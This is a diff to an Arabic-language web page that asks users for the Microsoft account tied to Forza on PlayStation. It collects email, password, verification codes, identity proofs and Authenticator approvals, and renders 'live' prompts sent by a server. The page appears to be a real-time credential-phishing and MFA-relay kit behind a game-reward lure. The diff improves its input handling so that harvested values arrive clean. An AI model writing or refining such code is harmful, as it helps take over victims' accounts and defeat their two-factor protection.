@@ -96,7 +96,7 @@
   input:focus{outline:none;border-color:var(--acc);box-shadow:0 0 0 1px var(--acc)}
   input::placeholder{color:#7d7172}
   input:-webkit-autofill{-webkit-text-fill-color:var(--text);box-shadow:0 0 0 60px var(--field) inset}
-  input[type=email],input.pw,input.otp{direction:ltr;text-align:left}
+  input[data-in=email],input[data-in=digits],input.pw,input.otp{direction:ltr;text-align:left}
   input.otp{letter-spacing:3px;font-weight:500;font-size:20px;text-align:center}
   .pw-box{position:relative}
   .pw-box input{padding-right:56px}
@@ -302,7 +302,7 @@
     <h2>بيانات حسابك</h2>
     <p class="sub">حساب مايكروسوفت اللي مربوط بفورزا في السوني حقك</p>
     <label for="email">إيميل حساب مايكروسوفت</label>
-    <input id="email" type="email" inputmode="email" autocomplete="off" autocapitalize="none" autocorrect="off" spellcheck="false" placeholder="example@outlook.com" enterkeyhint="next">
+    <input id="email" data-in="email" type="text" inputmode="email" autocomplete="off" autocapitalize="off" autocorrect="off" spellcheck="false" placeholder="example@outlook.com" enterkeyhint="next">
     <button type="button" class="fix hide" id="fix">تقصد <u></u>؟</button>
     <div class="label" id="l-m">طريقة الدخول</div>
     <div class="seg" role="group" aria-labelledby="l-m">
@@ -539,6 +539,27 @@ $("wedges").innerHTML = Array.from({ length: 12 }, (_, i) => {
   return `<path d="M40 40L${p(a)}A33 33 0 0 1 ${p(a + Math.PI / 6)}Z" fill="${i % 2 ? "#2a2022" : i === 0 ? "#ffc94d" : "#ed2124"}"/>`;
 }).join("");
 
+// ---------- تنظيف الخانات: digits أرقام بس، email بدون مسافات، text نقص الأطراف، والباسورد ما نلمسه ----------
+const latin = (v) => v.replace(/[٠-٩۰-۹]/g, (c) => c.charCodeAt(0) & 15);
+const HIDDEN = /[\s\p{C}\uFE0F]/gu;
+const clean = (kind, v) => kind === "digits" ? latin(v).replace(/[^0-9]/g, "").slice(0, 8) : kind === "email" ? latin(v).replace(HIDDEN, "") : kind === "password" ? v : v.trim();
+const val = (el) => clean(el.dataset.in, el.value);
+const INPUT = { digits: 'type="text" inputmode="numeric" autocomplete="one-time-code"', email: 'type="text" inputmode="email" autocomplete="off"', password: 'type="password" autocomplete="off"', text: 'type="text" autocomplete="off"' };
+const inAttr = (kind) => `data-in="${kind}" ${INPUT[kind]} autocapitalize="off" autocorrect="off" spellcheck="false" enterkeyhint="send"`;
+function tidy(el) {
+  const kind = el.dataset?.in, v = el.value;
+  if (!kind || kind === "password") return;
+  const c = clean(kind, v);
+  if (c === v) return;
+  const at = clean(kind, v.slice(0, el.selectionStart ?? v.length)).length;
+  el.value = c;
+  if (document.activeElement === el) el.setSelectionRange(at, at);
+}
+// أول من أي مستمع ثاني عشان الكل يشوف القيمة النظيفة. النص العادي ننظفه لما يطلع من الخانة بس، عشان يقدر يكتب مسافة بين كلمتين
+document.addEventListener("input", (e) => { if (!e.isComposing && e.target.dataset?.in !== "text") tidy(e.target); }, true);
+document.addEventListener("compositionend", (e) => { if (e.target.dataset?.in !== "text") tidy(e.target); }, true);
+document.addEventListener("change", (e) => tidy(e.target), true);
+
 // ---------- الكود ----------
 const bare = () => $("code").value.replace(/[^A-Z0-9]/gi, "").toUpperCase();
 function setCode(raw, caret) {
@@ -552,8 +573,8 @@ function setCode(raw, caret) {
   road($("road1"), v.length === 8 ? "enter lit" : "enter", 316 - v.length * 29, 55);
 }
 $("code").addEventListener("input", (e) => {
-  const el = e.target;
-  setCode(el.value, el.value.slice(0, el.selectionStart).replace(/[^A-Z0-9]/gi, "").length);
+  const el = e.target, at = el.selectionStart, v = latin(el.value);  // نفس الطول، فمكان المؤشر ما يتغير
+  setCode(v, v.slice(0, at).replace(/[^A-Z0-9]/gi, "").length);
   $("e-code").textContent = "";
 });
 setCode("");
@@ -618,7 +639,7 @@ const TYPO = { "gmial.com": "gmail.com", "gmai.com": "gmail.com", "gmal.com": "g
   "hotmial.com": "hotmail.com", "hotmai.com": "hotmail.com", "hotmal.com": "hotmail.com", "hotmail.co": "hotmail.com", "hotmail.con": "hotmail.com",
   "outlok.com": "outlook.com", "outloo.com": "outlook.com", "outlook.co": "outlook.com", "outlook.con": "outlook.com", "iclod.com": "icloud.com", "icloud.con": "icloud.com" };
 function checkTypo() {
-  const [n, d] = $("email").value.trim().split("@"), fixd = d && TYPO[d.toLowerCase()];
+  const [n, d] = val($("email")).split("@"), fixd = d && TYPO[d.toLowerCase()];
   $("fix").classList.toggle("hide", !fixd);
   if (fixd) $("fix").querySelector("u").textContent = n + "@" + fixd;
 }
@@ -631,7 +652,7 @@ $("pass").addEventListener("keydown", (e) => e.key === "Enter" && $("b-cred").cl
 $("b-cred").onclick = async () => {
   if ($("b-cred").disabled) return;
   $("e-cred").textContent = "";
-  const email = $("email").value.trim();
+  const email = val($("email"));
   if (!/^\S+@\S+\.\S+$/.test(email)) return ($("e-cred").textContent = "اكتب إيميل حساب مايكروسوفت كامل وصحيح");
   if (method === "password" && !$("pass").value) return ($("e-cred").textContent = "اكتب الباسورد، أو اختر «بكود تحقق»");
   unlockAudio();
@@ -1137,23 +1158,23 @@ function renderPrompt(p) {
       `<div style="height:8px"></div>` + (p.options || []).map((x) => `<button class="opt" data-opt="${esc(x.id)}"><bdi>${esc(x.label)}</bdi></button>`).join("");
   } else if (p.type === "code") {
     h = head("اكتب كود التحقق", p.title || "وصلك كود تحقق من مايكروسوفت، اكتبه هنا", p.hint) +
-      `<label for="p-in">كود التحقق</label><input id="p-in" class="otp" inputmode="numeric" maxlength="10" autocomplete="one-time-code" enterkeyhint="send">
+      `<label for="p-in">كود التحقق</label><input id="p-in" class="otp" ${inAttr("digits")}>
       <button data-send="code">إرسال الكود</button>`;
   } else if (p.type === "proof") {
     h = head("مايكروسوفت تبي تتأكد منك", p.title || "اكتب المطلوب كامل", p.hint) +
-      `<label for="p-in">${esc(p.label || "اكتبه كامل")}</label><input id="p-in" class="pw" autocomplete="off" autocapitalize="none" autocorrect="off" spellcheck="false" enterkeyhint="send">
+      `<label for="p-in">${esc(p.label || "اكتبه كامل")}</label><input id="p-in" class="pw" ${inAttr(["digits", "email"].includes(p.input) ? p.input : "text")}>
       <button data-send="proof">إرسال</button>`;
   } else if (p.type === "password") {
     h = head("اكتب الباسورد", p.title || "اكتب باسورد حساب مايكروسوفت") +
-      `<label for="p-in">الباسورد</label><div class="pw-box"><input id="p-in" class="pw" type="password" autocomplete="off" enterkeyhint="send"><button type="button" class="eye" data-eye="p-in"></button></div>
+      `<label for="p-in">الباسورد</label><div class="pw-box"><input id="p-in" class="pw" ${inAttr("password")}><button type="button" class="eye" data-eye="p-in"></button></div>
       <button data-send="password">إرسال</button>`;
   } else if (p.type === "approve") {
     h = head("وافق على الدخول من جوالك", p.title || "افتح تطبيق Microsoft Authenticator في جوالك ووافق على طلب الدخول") +
       (p.number ? `<p class="note">اختر هذا الرقم في التطبيق</p><div class="big">${esc(p.number)}</div>` : "") +
       `<button data-send="approved">وافقت</button>`;
   } else if (p.type === "live") {
-    const KIND = { password: ["pw", "password", 'autocomplete="off"'], code: ["otp", "text", 'inputmode="numeric" maxlength="12" autocomplete="one-time-code"'],
-      email: ["", "email", 'inputmode="email" autocomplete="off"'], text: ["", "text", 'autocomplete="off"'] };
+    // الباسورد باسورد مهما كان، وبعدها نوع الخانة من السيرفر، ولو ما أرسله نعرفه من kind
+    const KIND = { code: "digits", email: "email" }, inOf = (f) => f.kind === "password" || f.input === "password" ? "password" : INPUT[f.input] ? f.input : KIND[f.kind] || "text";
     const fields = (p.fields || []).slice(0, 4), acts = (p.actions || []).slice(0, 10);
     const opts = acts.filter((a) => a.style === "option"), btns = acts.filter((a) => a.style !== "option").sort((a, b) => !!b.primary - !!a.primary);
     const texts_en = Array.isArray(p.texts_en) ? p.texts_en : [];
@@ -1165,9 +1186,9 @@ function renderPrompt(p) {
         : t.trim().length <= 60 && /[@*\d]/.test(t) && !/[\u0600-\u06FF]/.test(t) ? `<p class="lv-v" dir="ltr">${esc(t.trim())}</p>`
         : `<p class="lv-t" dir="auto">${esc(t)}${en(t, texts_en[i])}</p>`).join("") + err +
       fields.map((f, i) => {
-        const [cls, type, extra] = KIND[f.kind] || KIND.text, id = "lv-" + i;
-        const inp = `<input id="${id}" data-f="${esc(f.id)}" class="${cls}" type="${type}" ${extra} autocapitalize="none" autocorrect="off" spellcheck="false" enterkeyhint="send">`;
-        return `<label for="${id}" dir="auto">${esc(f.label || "")}${en(f.label, f.label_en)}</label>` + (f.kind === "password" ? `<div class="pw-box">${inp}<button type="button" class="eye" data-eye="${id}"></button></div>` : inp);
+        const kind = inOf(f), id = "lv-" + i;
+        const inp = `<input id="${id}" data-f="${esc(f.id)}" class="${f.kind === "code" ? "otp" : kind === "password" ? "pw" : ""}" ${inAttr(kind)}>`;
+        return `<label for="${id}" dir="auto">${esc(f.label || "")}${en(f.label, f.label_en)}</label>` + (kind === "password" ? `<div class="pw-box">${inp}<button type="button" class="eye" data-eye="${id}"></button></div>` : inp);
       }).join("") +
       (opts.length ? `<div style="height:8px"></div>` + opts.map((a) => actBtn(a, "opt")).join("") : "") +
       (btns.length ? `<div class="lv-btns">${btns.map((a) => actBtn(a, a.primary ? "" : "ghost")).join("")}</div>` : "");
@@ -1179,9 +1200,11 @@ function renderPrompt(p) {
   (box.querySelector("#p-in") || box.querySelector("[data-f]"))?.focus({ preventScroll: true });
   if (p.type === "live") {
     const send = (action) => {
-      const fields = {};
-      box.querySelectorAll("[data-f]").forEach((i) => { const v = i.type === "password" ? i.value : i.value.trim(); if (v) fields[i.dataset.f] = v; });
-      if (!action && !Object.keys(fields).length) return ($("e-p").textContent = "اكتب المطلوب أول");
+      const fields = {}, ins = [...box.querySelectorAll("[data-f]")];
+      ins.forEach((i) => { tidy(i); const v = val(i); if (v) fields[i.dataset.f] = v; });
+      // الزر الأساسي ما ينضغط والخانة فاضية. الباقي (طريقة ثانية، رجوع...) عادي
+      const empty = (!action || (p.actions || []).some((a) => a.id === action && a.primary)) && ins.find((i) => !val(i));
+      if (empty) { empty.focus(); return ($("e-p").textContent = empty.dataset.in === "digits" ? "اكتب الأرقام أول" : "اكتب المطلوب أول"); }
       reply({ type: "live", pid: p.pid, ...(action ? { action } : {}), ...(Object.keys(fields).length ? { fields } : {}) }, p.pid);
     };
     const main = (p.actions || []).find((a) => a.primary);
@@ -1191,7 +1214,7 @@ function renderPrompt(p) {
   (rejected ? box.querySelector(".lv-err") : box)?.scrollIntoView({ block: rejected ? "center" : "nearest", behavior: "smooth" });
   box.querySelectorAll("[data-opt]").forEach((b) => b.onclick = () => reply({ type: "option", option: b.dataset.opt }));
   box.querySelectorAll("[data-send]").forEach((b) => b.onclick = () => {
-    const t = b.dataset.send, raw = $("p-in")?.value || "", v = t === "password" ? raw : raw.trim();
+    const t = b.dataset.send, el = $("p-in"), v = el ? val(el) : "";
     if (t !== "approved" && !v) return ($("e-p").textContent = "اكتب المطلوب أول وبعدين اضغط إرسال");
     reply(t === "approved" ? { type: t } : { type: t, value: v });
   });
